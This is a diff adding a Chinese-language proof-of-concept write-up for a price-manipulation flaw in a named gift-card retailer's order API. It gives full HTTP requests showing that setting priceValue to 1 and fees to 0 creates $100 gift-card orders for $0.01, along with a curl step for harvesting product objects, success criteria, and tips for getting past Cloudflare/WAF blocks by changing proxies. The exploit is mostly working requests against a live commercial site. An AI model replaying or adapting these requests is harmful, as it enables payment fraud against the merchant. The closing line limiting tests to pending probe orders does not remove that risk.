@@ -1,0 +1,57 @@
+# ReloadHero /api/get-order-id/ 客户端定价信任 → 0.01 USD 开 $100 礼品卡订单
+
+## 1. 前置条件
+- 目标：https://www.reloadhero.com（Next.js，API route 走 POST /api/get-order-id/）
+- 凭据：无。匿名即可建单。
+- 卡片对象来源：任意公开商品页的 __NEXT_DATA__，例：
+  `curl -s https://www.reloadhero.com/en/apple-itunes/ | grep -o '"uuid":"[^"]*"' | head`
+  需要的字段：uuid / sku / brand / nominalValue / nominalCurrency / priceValue / priceCurrency /
+  availableInCountries / redeemableInCountries / fixedServiceFee / percentageServiceFee / slug / quantity
+- **createOrder=true**，且请求体**不带 email**（带 email 时后端直接 204 空响应）。
+
+## 2. 基线请求（证明 amount 由客户端字段算出）
+POST /api/get-order-id/ HTTP/2
+Host: www.reloadhero.com
+Content-Type: application/json
+
+{"cartItems":[{"uuid":"ab82b021-0083-466a-8562-dc693ba0d019","sku":"iTunes-100-USD","brand":"Apple Gift Card","nominalValue":10000,"nominalCurrency":"USD","priceValue":10000,"priceCurrency":"USD","availableInCountries":["*"],"redeemableInCountries":["US"],"fixedServiceFee":700,"percentageServiceFee":0,"slug":"apple-itunes","quantity":1}],"billingDetails":null,"ipAddress":"172.71.238.10","createOrder":true,"customerId":"3f1a2b4c-1111-4d2e-9a3b-aa11bb22cc33","language":"en","seonSession":"","source":"cart","simulate":false,"bonusCode":"","discountAmount":0,"discountedSkus":[]}
+
+响应（200）：
+{"id":1159755,"order_id":"HMTKKHV7X6BGZ3F947A8","amount":107,"currency":"USD","status":"PENDING",
+ "client_secret":"<REDACTED>","payment_request_id":"HMTKKHV7X6BGZ3F947A8"}
+→ amount = priceValue 10000 分（$100）+ fixedServiceFee 700 分（$7）= $107.00
+
+## 3. 篡改请求（0 元购）
+同一请求体，仅改 cartItems[0] 的三个价格字段：
+  "priceValue": 1,
+  "fixedServiceFee": 0,
+  "percentageServiceFee": 0
+
+响应（200）：
+{"id":1159756,"order_id":"VSYD7ASSGH979TYE8MNW","amount":0.01,"currency":"USD","status":"PENDING",
+ "client_secret":"<REDACTED>","payment_request_id":"VSYD7ASSGH979TYE8MNW"}
+→ 面值 $100 的 iTunes 卡订单以 $0.01 创建，并签发支付用 client_secret。
+
+## 4. 排除「服务端按目录价算」的对照组
+| 变体 | 结果 |
+|---|---|
+| iTunes-100-USD，priceValue=1，fee=0 | amount=0.01（order VSYD7ASSGH979TYE8MNW） |
+| Amazon-100-USD(nominal 10000)，priceValue=1，fee=0 | amount=0.01（order PV4LG0YMLGX17R5Y8F95） |
+| 同上，quantity=3 | amount=0.03（order FHESHL2VD3763LGQWHG5） |
+| 伪造全 0 uuid + priceValue=2 | 仍建单成功，amount=0.02（order 6M98ETFPKJMKV33DQD5S） |
+| priceValue=0 / 负数 / 合计 0 | HTTP 204 空响应（被拒） |
+金额随 priceValue×quantity 线性变化 ⇒ 服务端不回查 sku 目录价，纯采信客户端。
+
+## 5. 判据
+- HTTP 200 + status=PENDING + 有 order_id 与 client_secret；且 amount == (priceValue*quantity + fixedServiceFee*quantity)/100
+- 对照基线（不改价）与篡改请求的 amount 差正好等于改掉的差值
+- 最小可下探金额 0.01 USD（0 被 204 拦）
+
+## 6. 常见失败原因
+- 请求体带 email → 204，无内容
+- priceValue 传 0 或负 → 204
+- 商品页改版导致 uuid/sku 失效 → 重新从 __NEXT_DATA__ 取当前有效卡对象
+- 走代理被 Cloudflare/WAF 拦 → 换直连或换出口后重放，先确认基线请求能拿到 200
+
+## 7. 边界
+验证只用自建 PENDING 探测订单，不进入真实支付、不触碰他人已购订单/兑换凭证。
